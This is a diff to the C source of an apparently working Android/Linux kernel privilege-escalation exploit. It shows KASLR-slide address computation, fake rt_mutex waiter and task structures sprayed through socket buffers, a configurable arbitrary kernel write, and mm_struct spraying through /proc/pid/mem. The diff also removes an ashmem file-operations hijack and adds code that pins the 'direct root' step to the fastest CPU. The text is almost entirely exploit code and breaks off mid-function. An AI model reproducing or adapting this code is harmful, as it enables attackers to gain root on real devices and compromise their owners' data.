@@ -9,92 +9,135 @@ static struct mm_ctx prepare_ctx;
 static struct mm_ctx spray_ctx;
 static struct mm_ctx pre_ctx;
 static struct mm_ctx post_ctx;
-static pid_t child_leak;
 
 uintptr_t page_base;
 uintptr_t fake_lock;
 uintptr_t fake_w0;
 uintptr_t fake_task;
-uintptr_t fake_parent;
-uintptr_t fake_right;
-uintptr_t fake_left;
-uintptr_t fake_fops;
-uintptr_t binwrite_target;
-int pselect_custom_write;
 uintptr_t pselect_custom_target;
 uintptr_t pselect_custom_value;
-char ashmem_path[256] = "/dev/ashmem";
+int pselect_custom_shape;
+int direct_root_cpu = -1;
 
-int kernelsnitch_collision_count(void) {
-  const char *arg = getenv("KSNITCH_COLLISIONS");
-  char *end = NULL;
-  unsigned long value;
+static cpu_set_t initial_affinity;
+static int initial_affinity_valid;
 
-  if (!arg || !*arg) {
-    return KSNITCH_COLLISIONS;
-  }
-  errno = 0;
-  value = strtoul(arg, &end, 0);
-  if (errno || !end || *end || value == 0 || value > 64) {
-    pr_warning("bad KSNITCH_COLLISIONS value=%s; using %d\n",
-               arg, KSNITCH_COLLISIONS);
-    return KSNITCH_COLLISIONS;
-  }
-  return (int)value;
-}
-
-int env_flag(const char *name, int def) {
-  const char *arg = getenv(name);
-
-  if (!arg || !*arg) {
-    return def;
-  }
-  if (!strcmp(arg, "0") || !strcasecmp(arg, "false") ||
-      !strcasecmp(arg, "no")) {
+static int read_sysfs_u64(const char *path, uint64_t *out) {
+  char buf[64];
+  int fd = open(path, O_RDONLY | O_CLOEXEC);
+  if (fd < 0) {
     return 0;
   }
+  ssize_t n = read(fd, buf, sizeof(buf) - 1);
+  int saved_errno = errno;
+  close(fd);
+  if (n <= 0) {
+    errno = saved_errno;
+    return 0;
+  }
+  buf[n] = 0;
+
+  char *end = NULL;
+  errno = 0;
+  unsigned long long value = strtoull(buf, &end, 10);
+  if (errno || end == buf) {
+    return 0;
+  }
+  while (*end == ' ' || *end == '\t' || *end == '\r' || *end == '\n') {
+    end++;
+  }
+  if (*end) {
+    return 0;
+  }
+  *out = (uint64_t)value;
   return 1;
 }
 
-int env_int_range(const char *name, int def, int min, int max) {
-  const char *arg = getenv(name);
-  char *end = NULL;
-  long value;
-
-  if (!arg || !*arg) {
-    return def;
+int init_direct_root_cpu(void) {
+  if (sched_getaffinity(0, sizeof(initial_affinity), &initial_affinity) != 0) {
+    return 0;
   }
-  errno = 0;
-  value = strtol(arg, &end, 0);
-  if (errno || !end || *end || value < min || value > max) {
-    pr_warning("bad %s value=%s; using %d\n", name, arg, def);
-    return def;
+  initial_affinity_valid = 1;
+
+  long configured = sysconf(_SC_NPROCESSORS_CONF);
+  if (configured <= 0 || configured > CPU_SETSIZE) {
+    configured = CPU_SETSIZE;
   }
-  return (int)value;
+
+  int best = -1;
+  int fallback = -1;
+  uint64_t best_freq = 0;
+  uint64_t best_capacity = 0;
+  for (int cpu = 0; cpu < configured; cpu++) {
+    if (!CPU_ISSET(cpu, &initial_affinity)) {
+      continue;
+    }
+
+    char path[160];
+    uint64_t online = 1;
+    snprintf(path, sizeof(path),
+             "/sys/devices/system/cpu/cpu%d/online", cpu);
+    if (read_sysfs_u64(path, &online) && online != 1) {
+      continue;
+    }
+    fallback = cpu;
+
+    uint64_t freq = 0;
+    snprintf(path, sizeof(path),
+             "/sys/devices/system/cpu/cpu%d/cpufreq/cpuinfo_max_freq", cpu);
+    if (!read_sysfs_u64(path, &freq)) {
+      snprintf(path, sizeof(path),
+               "/sys/devices/system/cpu/cpu%d/cpufreq/scaling_max_freq", cpu);
+      if (!read_sysfs_u64(path, &freq)) {
+        continue;
+      }
+    }
+
+    uint64_t capacity = 0;
+    snprintf(path, sizeof(path),
+             "/sys/devices/system/cpu/cpu%d/cpu_capacity", cpu);
+    (void)read_sysfs_u64(path, &capacity);
+
+    if (best < 0 || freq > best_freq ||
+        (freq == best_freq && capacity > best_capacity) ||
+        (freq == best_freq && capacity == best_capacity && cpu > best)) {
+      best = cpu;
+      best_freq = freq;
+      best_capacity = capacity;
+    }
+  }
+
+  if (best < 0) {
+    int current = sched_getcpu();
+    if (current >= 0 && current < CPU_SETSIZE &&
+        CPU_ISSET(current, &initial_affinity)) {
+      best = current;
+    } else {
+      best = fallback;
+    }
+    if (best >= 0) {
+      pr_warning("CPU max frequency unavailable; fallback cpu=%d\n", best);
+    }
+  }
+  if (best < 0) {
+    errno = ENODEV;
+    return 0;
+  }
+
+  direct_root_cpu = best;
+  pr_success("runtime performance cpu=%d max_freq=%llu capacity=%llu\n",
+             best, (unsigned long long)best_freq,
+             (unsigned long long)best_capacity);
+  return 1;
 }
 
-void setup_kernelsnitch(void) {
-  int cpu_count = (int)sysconf(_SC_NPROCESSORS_ONLN);
-  ks = kernelsnitch_setup(
-      MM_STRUCT_SZ, MM_ORDER, cpu_count, kernelsnitch_collision_count(), 0, 0);
-}
-
-int kernelsnitch_collisions_ready(void) {
-  return kernelsnitch_found_collisions(ks);
-}
-
-void run_kernelsnitch_bruteforce(void) {
-  kernelsnitch_bruteforce(ks);
-}
-
-uintptr_t current_kernelsnitch_mm_struct(void) {
-  return ks->mm_struct;
-}
-
-uintptr_t cleanup_kernelsnitch(void) {
-  uintptr_t leaked = kernelsnitch_cleanup(ks);
-  ks = NULL;
-  return leaked;
+int restore_initial_affinity(void) {
+  if (!initial_affinity_valid) {
+    errno = EINVAL;
+    return 0;
+  }
+  return sched_setaffinity(
+      0, sizeof(initial_affinity), &initial_affinity) == 0;
 }
 
 __attribute__((weak))
@@ -120,7 +163,6 @@ void read_first_line(const char *path, char *buf, size_t len) {
   close(fd);
   if (n <= 0) {
     errno = saved_errno;
-    snprintf(buf, len, "unreadable");
     return;
   }
   buf[n] = 0;
@@ -132,36 +174,16 @@ void log_startup_context(void) {
   char enforce[32];
   read_first_line("/proc/self/attr/current", attr, sizeof(attr));
   read_first_line("/sys/fs/selinux/enforce", enforce, sizeof(enforce));
-  pr_success("startup context pid=%d uid=%u euid=%u gid=%u egid=%u attr=%s enforce=%s\n",
-             getpid(), getuid(), geteuid(), getgid(), getegid(), attr,
-             enforce);
-  pr_success("build config pid=%d slide=pselect main=pselect\n", getpid());
-  pr_success("p0 profile pid=%d phys_offset=%016llx kernel_phys_load=%016llx "
-             "delta=%016llx slide_logger=%016llx bootid_data=%016llx "
-             "init_task=%016llx root_tg=%016llx sysctl_bootid=%016llx\n",
-             getpid(), (unsigned long long)P0_PHYS_OFFSET,
-             (unsigned long long)P0_KERNEL_PHYS_LOAD,
-             (unsigned long long)P0_KERNEL_PHYS_DELTA,
-             (unsigned long long)SLIDE_NFULNL_LOGGER,
-             (unsigned long long)SLIDE_RANDOM_BOOT_ID_DATA,
-             (unsigned long long)SLIDE_INIT_TASK,
-             (unsigned long long)SLIDE_ROOT_TASK_GROUP,
-             (unsigned long long)SLIDE_SYSCTL_BOOTID);
+  pr_success("startup pid=%d uid=%u attr=%s enforce=%s direct_cpu=%d\n",
+             getpid(), getuid(), attr, enforce, direct_root_cpu);
 }
 
 void log_slide_child_context(void) {
-  char attr[256];
-  char enforce[32];
-  read_first_line("/proc/self/attr/current", attr, sizeof(attr));
-  read_first_line("/sys/fs/selinux/enforce", enforce, sizeof(enforce));
-  pr_success("slide child context route=%s pid=%d uid=%u euid=%u gid=%u "
-             "egid=%u attr=%s enforce=%s\n",
-             "pselect", getpid(), getuid(), geteuid(), getgid(), getegid(),
-             attr, enforce);
+  pr_success("slide child pid=%d uid=%u direct_cpu=%d\n",
+             getpid(), getuid(), direct_root_cpu);
 }
 
 void disable_rseq_for_thread(void) {
-  return;
 }
 
 long futex_op(uint32_t *uaddr, int op, uint32_t val,
@@ -179,109 +201,11 @@ long sched_setattr_tid(int tid, int nice_value) {
   return syscall(SYS_sched_setattr, tid, &attr, 0);
 }
 
-int try_cache_ashmem_path(const char *path) {
-  int fd = open(path, O_RDWR | O_CLOEXEC);
-  if (fd < 0) {
-    return 0;
-  }
-
-  close(fd);
-  snprintf(ashmem_path, sizeof(ashmem_path), "%s", path);
-  return 1;
-}
-
-int same_rdev_path(const char *path, dev_t rdev) {
-  struct stat st;
-  if (stat(path, &st) != 0) {
-    return 0;
-  }
-  return S_ISCHR(st.st_mode) && st.st_rdev == rdev;
-}
-
-void init_ashmem_path(void) {
-#ifdef TARGET_DEVICE_PATH
-  snprintf(ashmem_path, sizeof(ashmem_path), "%s", TARGET_DEVICE_PATH);
-  return;
-#endif
-
-  char boot_id[128];
-  int fd = open("/proc/sys/kernel/random/boot_id", O_RDONLY | O_CLOEXEC);
-  if (fd >= 0) {
-    ssize_t n = read(fd, boot_id, sizeof(boot_id) - 1);
-    close(fd);
-    if (n > 0) {
-      boot_id[n] = 0;
-      boot_id[strcspn(boot_id, "\r\n")] = 0;
-
-      char path[256];
-      snprintf(path, sizeof(path), "/dev/ashmem%s", boot_id);
-      if (try_cache_ashmem_path(path)) {
-        return;
-      }
-    }
-  }
-
-  struct stat base;
-  int have_base = stat("/dev/ashmem", &base) == 0;
-  have_base = have_base && S_ISCHR(base.st_mode);
-  DIR *dir = opendir("/dev");
-  if (dir && have_base) {
-    struct dirent *de;
-    while ((de = readdir(dir)) != NULL) {
-      if (strncmp(de->d_name, "ashmem", 6) != 0 ||
-          strcmp(de->d_name, "ashmem") == 0) {
-        continue;
-      }
-
-      char path[256];
-      snprintf(path, sizeof(path), "/dev/%s", de->d_name);
-      if (same_rdev_path(path, base.st_rdev) &&
-          try_cache_ashmem_path(path)) {
-        closedir(dir);
-        return;
-      }
-    }
-  }
-  if (dir) {
-    closedir(dir);
-  }
-}
-
-int open_ashmem_device(void) {
-#ifdef TARGET_DEVICE_PATH
-  return open(TARGET_DEVICE_PATH, O_RDWR | O_CLOEXEC);
-#else
-  return open(ashmem_path, O_RDWR | O_CLOEXEC);
-#endif
-}
-
-int has_zero_byte(uintptr_t value) {
-  for (int i = 0; i < 8; i++) {
-    if (((value >> (i * 8)) & 0xff) == 0) {
-      return 1;
-    }
-  }
-  return 0;
-}
-
-uintptr_t p0_data_alias(uintptr_t image_addr) {
-  uintptr_t off = image_addr - KIMAGE_TEXT_BASE;
-  uintptr_t phys = P0_KERNEL_PHYS_LOAD + off;
-  return ((phys - P0_PHYS_OFFSET) | P0_PAGE_OFFSET);
-}
-
 uintptr_t p0_alias_image_offset(uintptr_t data_alias) {
   return (data_alias - P0_PAGE_OFFSET) - P0_KERNEL_PHYS_DELTA;
 }
 
-uintptr_t data_addr(uintptr_t image_addr) {
-  return p0_data_alias(image_addr);
-}
-
 uintptr_t kaslr_image_addr(uintptr_t image_addr) {
-  if (!kaslr_done) {
-    return image_addr;
-  }
   return kaslr_base + (image_addr - KIMAGE_TEXT_BASE);
 }
 
@@ -289,50 +213,26 @@ uintptr_t text_addr(uintptr_t image_addr) {
   return kaslr_image_addr(image_addr);
 }
 
-uintptr_t slide_canon_addr(uintptr_t data_alias) {
-  return kaslr_base + p0_alias_image_offset(data_alias);
-}
-
 uintptr_t canon_addr(uintptr_t image_addr) {
-  return text_addr(image_addr);
+  return kaslr_image_addr(image_addr);
 }
 
 uintptr_t pselect_write_value(void) {
-  if (pselect_custom_write) {
-    return pselect_custom_value;
-  }
-  return fake_fops;
+  return pselect_custom_value;
 }
 
 uintptr_t pselect_write_target(void) {
-  if (pselect_custom_write) {
-    return pselect_custom_target;
-  }
-  return data_addr(ASHMEM_MISC_FOPS);
-}
-
-int pselect_custom_write_enabled(void) {
-  return pselect_custom_write;
+  return pselect_custom_target;
 }
 
 int pselect_write_shape(void) {
-  if (!pselect_custom_write) {
-    return 0;
-  }
-  return env_int_range("TMP_UNAME_PSELECT_WRITE_SHAPE",
-                       PSELECT_WRITE_SHAPE_DEFAULT, 0, 1);
+  return pselect_custom_shape;
 }
 
-void set_pselect_write(uintptr_t target, uintptr_t value) {
+void set_pselect_write(uintptr_t target, uintptr_t value, int shape) {
   pselect_custom_target = target;
   pselect_custom_value = value;
-  pselect_custom_write = 1;
-}
-
-void clear_pselect_write(void) {
-  pselect_custom_write = 0;
-  pselect_custom_target = 0;
-  pselect_custom_value = 0;
+  pselect_custom_shape = shape;
 }
 
 void put64(unsigned char *p, size_t off, uint64_t value) {
@@ -343,59 +243,7 @@ void put32(unsigned char *p, size_t off, uint32_t value) {
   memcpy(p + off, &value, sizeof(value));
 }
 
-void put_fake_fops_table(unsigned char *p, size_t off) {
-  put64(p, off + FOPS_OWNER_OFF, 0);
-  put64(p, off + FOPS_LLSEEK_OFF, fake_w0 + WAITER_PI_TREE_ENTRY_OFF);
-  put64(p, off + FOPS_READ_OFF, 0);
-  put64(p, off + FOPS_WRITE_OFF, 0);
-  put64(p, off + FOPS_READ_ITER_OFF, text_addr(CONFIGFS_READ_ITER));
-  put64(p, off + FOPS_WRITE_ITER_OFF, text_addr(CONFIGFS_BIN_WRITE_ITER));
-  put64(p, off + FOPS_IOCTL_OFF, text_addr(ASHMEM_IOCTL));
-  put64(p, off + FOPS_COMPAT_IOCTL_OFF, text_addr(ASHMEM_COMPAT_IOCTL));
-  put64(p, off + FOPS_MMAP_OFF, text_addr(ASHMEM_MMAP));
-  put64(p, off + FOPS_OPEN_OFF, text_addr(ASHMEM_OPEN));
-  put64(p, off + FOPS_RELEASE_OFF, text_addr(ASHMEM_RELEASE));
-  put64(p, off + FOPS_SPLICE_READ_OFF, text_addr(COPY_SPLICE_READ));
-  put64(p, off + FOPS_SHOW_FDINFO_OFF, text_addr(ASHMEM_SHOW_FDINFO));
-}
-
-int try_put_blob_no_zeros(int fd, const unsigned char *blob, size_t len) {
-  char name[ASHMEM_NAME_LEN];
-  memset(name, 0x41, sizeof(name));
-
-  for (size_t i = 0; i < len; i++) {
-    name[i] = blob[i] ? blob[i] : 1;
-  }
-  name[len] = 0;
-  return ioctl(fd, ASHMEM_SET_NAME, name);
-}
-
-int try_put_blob_zero_at(int fd, const unsigned char *blob, size_t pos) {
-  char name[ASHMEM_NAME_LEN];
-  memset(name, 0x41, sizeof(name));
-
-  for (size_t i = 0; i < pos; i++) {
-    name[i] = blob[i] ? blob[i] : 1;
-  }
-  name[pos] = 0;
-  return ioctl(fd, ASHMEM_SET_NAME, name);
-}
-
-int try_set_ashmem_name_blob(int fd, const unsigned char *blob, size_t len) {
-  if (try_put_blob_no_zeros(fd, blob, len) != 0) {
-    return -1;
-  }
-
-  for (size_t i = len; i > 0; i--) {
-    if (blob[i - 1] == 0 &&
-        try_put_blob_zero_at(fd, blob, i - 1) != 0) {
-      return -1;
-    }
-  }
-  return 0;
-}
-
-pid_t clone_child(void) {
+static pid_t clone_child(void) {
   pid_t child = SYSCHK(syscall(SYS_clone, SIGCHLD, NULL, NULL, NULL, 0));
   if (child == 0) {
     SYSCHK(prctl(PR_SET_PDEATHSIG, SIGKILL));
@@ -410,29 +258,23 @@ pid_t clone_child(void) {
   return child;
 }
 
-pid_t clone_leak_child(void) {
+static pid_t clone_leak_child(void) {
   pid_t child = SYSCHK(syscall(SYS_clone, SIGCHLD, NULL, NULL, NULL, 0));
   if (child == 0) {
-    /*
-     * kernelsnitch_setup() keeps the allocator parent on CORE (CPU0), but the
-     * collision scan is compute-bound and becomes impractically slow when the
-     * little core is clamped during Doze.  Re-pin only this child before it
-     * creates the futex pile; all waiter threads inherit the performance CPU.
-     */
-    pin_to_core(DIRECT_ROOT_CPU);
+    pin_to_core((size_t)direct_root_cpu);
     kernelsnitch_find_collisions(ks);
-    exit(0);
+    _exit(0);
   }
   return child;
 }
 
-int open_memfd(pid_t child) {
+static int open_memfd(pid_t child) {
   char path[64];
   snprintf(path, sizeof(path), "/proc/%d/mem", child);
-  return SYSCHK(open(path, O_RDONLY));
+  return SYSCHK(open(path, O_RDONLY | O_CLOEXEC));
 }
 
-void kill_child(pid_t child) {
+static void kill_child(pid_t child) {
   if (child <= 0) {
     return;
   }
@@ -449,19 +291,17 @@ void close_reclaim_sockets(void) {
   }
 }
 
-void close_ctx_memfds(struct mm_ctx *ctx) {
+static void close_ctx_memfds(struct mm_ctx *ctx) {
   for (size_t i = 0; i < ctx->mm_cnt; i++) {
-    if (ctx->memfds[i] > 0) {
+    if (ctx->memfds[i] >= 0) {
       close(ctx->memfds[i]);
       ctx->memfds[i] = -1;
     }
   }
 }
 
-void free_ctx_storage(struct mm_ctx *ctx) {
-  free(ctx->childs);
+static void free_ctx_storage(struct mm_ctx *ctx) {
   free(ctx->memfds);
-  ctx->childs = NULL;
   ctx->memfds = NULL;
   ctx->mm_cnt = 0;
 }
@@ -471,10 +311,6 @@ void cleanup_page_prepare_state(void) {
   close_ctx_memfds(&spray_ctx);
   close_ctx_memfds(&pre_ctx);
   close_ctx_memfds(&post_ctx);
-  if (memfd_leak > 0) {
-    close(memfd_leak);
-    memfd_leak = -1;
-  }
   free_ctx_storage(&prepare_ctx);
   free_ctx_storage(&spray_ctx);
   free_ctx_storage(&pre_ctx);
@@ -483,41 +319,40 @@ void cleanup_page_prepare_state(void) {
   skb_buf = NULL;
 }
 
-int clone_memfd(void) {
+static int clone_memfd(void) {
   pid_t child = clone_child();
   int fd = open_memfd(child);
   kill_child(child);
   return fd;
 }
 
-void prepare_ctxs(void) {
-  // 成功链每代使用 8 个 prepare slab：8 * 25 = 200 个 mm。
-  prepare_ctx.mm_cnt = 8 * mm_objs_per_slab;
-  prepare_ctx.childs = calloc(sizeof(pid_t), prepare_ctx.mm_cnt);
-  prepare_ctx.memfds = calloc(sizeof(int), prepare_ctx.mm_cnt);
-
-  spray_ctx.mm_cnt = (1 + MM_PARTIALS) * mm_objs_per_slab;
-  spray_ctx.childs = calloc(sizeof(pid_t), spray_ctx.mm_cnt);
-  spray_ctx.memfds = calloc(sizeof(int), spray_ctx.mm_cnt);
-
-  pre_ctx.mm_cnt = mm_objs_per_slab - 1;
-  pre_ctx.childs = calloc(sizeof(pid_t), pre_ctx.mm_cnt);
-  pre_ctx.memfds = calloc(sizeof(int), pre_ctx.mm_cnt);
-
-  post_ctx.mm_cnt = mm_objs_per_slab;
-  post_ctx.childs = calloc(sizeof(pid_t), post_ctx.mm_cnt);
-  post_ctx.memfds = calloc(sizeof(int), post_ctx.mm_cnt);
+static void init_ctx(struct mm_ctx *ctx, size_t count) {
+  ctx->mm_cnt = count;
+  ctx->memfds = malloc(count * sizeof(*ctx->memfds));
+  if (!ctx->memfds) {
+    pr_error("mm context allocation failed count=%zu\n", count);
+  }
+  for (size_t i = 0; i < count; i++) {
+    ctx->memfds[i] = -1;
+  }
 }
 
-static void put_p9_fops_waiter(unsigned char *p, uintptr_t write_pc,
-                               uintptr_t write_right, uintptr_t write_left,
-                               uint64_t waiter_task) {
+static void prepare_ctxs(void) {
+  init_ctx(&prepare_ctx, 8 * mm_objs_per_slab);
+  init_ctx(&spray_ctx, (1 + MM_PARTIALS) * mm_objs_per_slab);
+  init_ctx(&pre_ctx, mm_objs_per_slab - 1);
+  init_ctx(&post_ctx, mm_objs_per_slab);
+}
+
+static void put_direct_waiter(
+    unsigned char *p, uintptr_t parent, uintptr_t right,
+    uintptr_t left, uint64_t waiter_task) {
   put64(p, W0_OFF + WAITER_TREE_ENTRY_OFF + 0x00, 1);
   put64(p, W0_OFF + WAITER_TREE_ENTRY_OFF + 0x08, 0);
   put64(p, W0_OFF + WAITER_TREE_ENTRY_OFF + 0x10, 0);
-  put64(p, W0_OFF + WAITER_PI_TREE_ENTRY_OFF + 0x00, write_pc);
-  put64(p, W0_OFF + WAITER_PI_TREE_ENTRY_OFF + 0x08, write_right);
-  put64(p, W0_OFF + WAITER_PI_TREE_ENTRY_OFF + 0x10, write_left);
+  put64(p, W0_OFF + WAITER_PI_TREE_ENTRY_OFF + 0x00, parent);
+  put64(p, W0_OFF + WAITER_PI_TREE_ENTRY_OFF + 0x08, right);
+  put64(p, W0_OFF + WAITER_PI_TREE_ENTRY_OFF + 0x10, left);
   put32(p, W0_OFF + FAKE_WAITER_PI_TREE_PRIO_OFF, FAKE_WAITER_PRIO);
   put64(p, W0_OFF + FAKE_WAITER_PI_TREE_DEADLINE_OFF, 0);
   put64(p, W0_OFF + WAITER_TASK_OFF, waiter_task);
@@ -529,242 +364,128 @@ static void put_p9_fops_waiter(unsigned char *p, uintptr_t write_pc,
 }
 
 int prepare_skb_payload(uintptr_t base, int payload_mode) {
+  if (payload_mode != PAGE_PAYLOAD_SLIDE &&
+      payload_mode != PAGE_PAYLOAD_FOPS) {
+    return 0;
+  }
   memset(skb_buf, 0, SKB_SEND_SIZE);
 
-  int payload_delta = SKB_DATA_DELTA;
-  if (payload_mode == PAGE_PAYLOAD_SLIDE) {
-    payload_delta = env_int_range(
-        "SLIDE_SKB_DATA_DELTA", SKB_DATA_DELTA, -0x8000, 0x8000);
-  }
-  uintptr_t payload_base = base + payload_delta;
-
+  uintptr_t payload_base = base + SKB_DATA_DELTA;
   fake_lock = payload_base + LOCK_OFF;
   fake_w0 = payload_base + W0_OFF;
   fake_task = payload_base + FAKE_TASK_OFF;
-  fake_fops = payload_base + FOPS_TABLE_OFF;
-  int write_shape = pselect_write_shape();
-  uintptr_t write_target = pselect_write_target();
-  uintptr_t write_value = pselect_write_value();
 
-  if (payload_mode == PAGE_PAYLOAD_FOPS) {
-    if (!pselect_custom_write_enabled()) {
-      fake_parent = write_value;
-      fake_right = write_target;
-      fake_left = 0;
-    } else if (write_shape == 1 && write_target >= 8) {
-      fake_parent = write_target - 8;
-      fake_right = write_value;
-      fake_left = 0;
-    } else {
-      fake_parent = write_value;
-      fake_right = 0;
-      fake_left = write_target;
-    }
-    binwrite_target = payload_base + SCRATCH_OFF;
+  uintptr_t parent;
+  uintptr_t right;
+  uintptr_t left;
+  uint64_t waiter_task;
+  uint64_t task_group;
+  uint64_t pi_top_task;
+
+  if (payload_mode == PAGE_PAYLOAD_SLIDE) {
+    parent = SLIDE_LOGGERS_0_1;
+    right = 0;
+    left = SLIDE_RANDOM_BOOT_ID_DATA;
+    waiter_task = SLIDE_INIT_TASK;
+    task_group = SLIDE_ROOT_TASK_GROUP;
+    pi_top_task = SLIDE_INIT_TASK;
   } else {
-    fake_parent = data_addr(ASHMEM_MISC_FOPS) - 8;
-    fake_right = fake_fops;
-    fake_left = payload_base + LEFT_OFF;
-    binwrite_target = payload_base + FOPS_OFF + 0x700;
-  }
-
-  uintptr_t write_pc = write_value;
-  uintptr_t write_right = 0;
-  uintptr_t write_left = write_target;
-  uint64_t waiter_task = text_addr(INIT_TASK);
-  uint64_t task_group = text_addr(ROOT_TASK_GROUP);
-  uint64_t pi_top_task = text_addr(INIT_TASK);
-  int slide_owner_null_shape =
-      payload_mode == PAGE_PAYLOAD_SLIDE &&
-      env_flag("SLIDE_OWNER_NULL_SHAPE", 0);
-  int slide_fake_task_pi_waiters_zero =
-      payload_mode == PAGE_PAYLOAD_SLIDE &&
-      env_flag("SLIDE_FAKE_TASK_PI_WAITERS_ZERO", 0);
-  int slide_fake_task_root_task_group =
-      payload_mode == PAGE_PAYLOAD_SLIDE &&
-      env_flag("SLIDE_FAKE_TASK_ROOT_TASK_GROUP", 0);
-  int slide_fake_task_pi_top_init =
-      payload_mode == PAGE_PAYLOAD_SLIDE &&
-      env_flag("SLIDE_FAKE_TASK_PI_TOP_INIT", 0);
-  if (payload_mode == PAGE_PAYLOAD_FOPS && pselect_custom_write_enabled()) {
+    parent = pselect_custom_value;
+    right = 0;
+    left = pselect_custom_target;
+    if (pselect_custom_shape == 1) {
+      if (pselect_custom_target < 8) {
+        return 0;
+      }
+      parent = pselect_custom_target - 8;
+      right = pselect_custom_value;
+      left = 0;
+    }
     waiter_task = fake_task;
     task_group = 0;
     pi_top_task = fake_task;
   }
-  if (payload_mode == PAGE_PAYLOAD_SLIDE) {
-    write_pc = SLIDE_LOGGERS_0_1;
-    write_right = 0;
-    write_left = SLIDE_RANDOM_BOOT_ID_DATA;
-    if (env_flag("SLIDE_FAKE_TASK", 0)) {
-      waiter_task = fake_task;
-      task_group = slide_fake_task_root_task_group ?
-          SLIDE_ROOT_TASK_GROUP : 0;
-      pi_top_task = slide_fake_task_pi_top_init ?
-          SLIDE_INIT_TASK : fake_task;
-    } else {
-      waiter_task = SLIDE_INIT_TASK;
-      task_group = SLIDE_ROOT_TASK_GROUP;
-      pi_top_task = SLIDE_INIT_TASK;
-    }
-    if (slide_owner_null_shape) {
-      pi_top_task = 0;
-    }
-  } else if (!pselect_custom_write_enabled()) {
-    write_pc = write_value;
-    write_right = write_target;
-    write_left = 0;
-  } else if (write_shape == 1 && write_target >= 8) {
-    write_pc = write_target - 8;
-    write_right = write_value;
-    write_left = 0;
-  }
-
-  pr_info("fake payload mode=%d write_shape=%d lock=%016zx w0=%016zx "
-          "task=%016zx write_parent=%016zx write_right=%016zx "
-          "write_left=%016zx\n",
-          payload_mode, write_shape, fake_lock, fake_w0, fake_task,
-          write_pc, write_right, write_left);
 
   for (size_t chunk = 0; chunk < SKB_SEND_SIZE; chunk += ORDER3_SIZE) {
-    unsigned char *p = skb_buf + chunk + SKB_FRAG_BIAS;
+    unsigned char *p = skb_buf + chunk;
 
     put32(p, LOCK_OFF + 0x00, 0);
-    if (payload_mode == PAGE_PAYLOAD_SLIDE &&
-        !env_flag("SLIDE_STAGE0_LOCK_SHAPE", 0) &&
-        !slide_owner_null_shape) {
+    if (payload_mode == PAGE_PAYLOAD_SLIDE) {
       put64(p, LOCK_OFF + 0x08, 0);
       put64(p, LOCK_OFF + 0x10, 0);
       put64(p, LOCK_OFF + 0x18, 0);
     } else {
       put64(p, LOCK_OFF + 0x08, fake_w0);
       put64(p, LOCK_OFF + 0x10, fake_w0);
-      put64(p, LOCK_OFF + 0x18,
-            slide_owner_null_shape ? 1 : (fake_task | 1));
+      put64(p, LOCK_OFF + 0x18, fake_task | 1);
     }
 
-    if (payload_mode == PAGE_PAYLOAD_FOPS) {
-      put_p9_fops_waiter(p, write_pc, write_right, write_left, waiter_task);
-    } else {
-      put64(p, W0_OFF + 0x00, 1);
-      put64(p, W0_OFF + 0x08, 0);
-      put64(p, W0_OFF + 0x10, 0);
-      put32(p, W0_OFF + FAKE_WAITER_TREE_PRIO_OFF, FAKE_WAITER_PRIO);
-      put64(p, W0_OFF + FAKE_WAITER_TREE_DEADLINE_OFF, 0);
-      put64(p, W0_OFF + FAKE_WAITER_PI_TREE_ENTRY_OFF + 0x00, write_pc);
-      put64(p, W0_OFF + FAKE_WAITER_PI_TREE_ENTRY_OFF + 0x08, write_right);
-      put64(p, W0_OFF + FAKE_WAITER_PI_TREE_ENTRY_OFF + 0x10, write_left);
-      put32(p, W0_OFF + FAKE_WAITER_PI_TREE_PRIO_OFF, FAKE_WAITER_PRIO);
-      put64(p, W0_OFF + FAKE_WAITER_PI_TREE_DEADLINE_OFF, 0);
-      put64(p, W0_OFF + FAKE_WAITER_TASK_OFF, waiter_task);
-      put64(p, W0_OFF + FAKE_WAITER_LOCK_OFF, fake_lock);
-      put32(p, W0_OFF + FAKE_WAITER_WAKE_STATE_OFF, 0);
-      put64(p, W0_OFF + FAKE_WAITER_WW_CTX_OFF, 0);
-    }
+    put_direct_waiter(p, parent, right, left, waiter_task);
 
     put32(p, FAKE_TASK_OFF + FAKE_TASK_USAGE_OFF, 0x100);
     put32(p, FAKE_TASK_OFF + FAKE_TASK_PRIO_OFF, FAKE_TASK_PRIO);
     put32(p, FAKE_TASK_OFF + FAKE_TASK_NORMAL_PRIO_OFF, FAKE_TASK_PRIO);
     put32(p, FAKE_TASK_OFF + FAKE_TASK_UCLAMP_REQ_OFF,
           FAKE_UCLAMP_MIN_ACTIVE);
-    put32(p, FAKE_TASK_OFF + FAKE_TASK_UCLAMP_REQ_OFF + 0x04,
+    put32(p, FAKE_TASK_OFF + FAKE_TASK_UCLAMP_REQ_OFF + 4,
           FAKE_UCLAMP_MAX_ACTIVE);
     put32(p, FAKE_TASK_OFF + FAKE_TASK_UCLAMP_OFF,
           FAKE_UCLAMP_MIN_ACTIVE);
-    put32(p, FAKE_TASK_OFF + FAKE_TASK_UCLAMP_OFF + 0x04,
+    put32(p, FAKE_TASK_OFF + FAKE_TASK_UCLAMP_OFF + 4,
           FAKE_UCLAMP_MAX_ACTIVE);
     put32(p, FAKE_TASK_OFF + FAKE_TASK_PI_LOCK_OFF, 0);
-    if (payload_mode == PAGE_PAYLOAD_FOPS || slide_owner_null_shape ||
-        slide_fake_task_pi_waiters_zero) {
-      put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF, 0);
-      put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF + 0x08, 0);
-    } else {
+    if (payload_mode == PAGE_PAYLOAD_SLIDE) {
       put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF,
             fake_w0 + FAKE_WAITER_PI_TREE_ENTRY_OFF);
-      put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF + 0x08,
+      put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF + 8,
             fake_w0 + FAKE_WAITER_PI_TREE_ENTRY_OFF);
+    } else {
+      put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF, 0);
+      put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF + 8, 0);
     }
     put64(p, FAKE_TASK_OFF + FAKE_TASK_TASK_GROUP_OFF, task_group);
     put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_TOP_TASK_OFF, pi_top_task);
     put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_BLOCKED_ON_OFF, 0);
-
-    put64(p, RIGHT_OFF + 0x00, fake_parent);
-    put64(p, RIGHT_OFF + 0x08, 0);
-    put64(p, RIGHT_OFF + 0x10, 0);
-
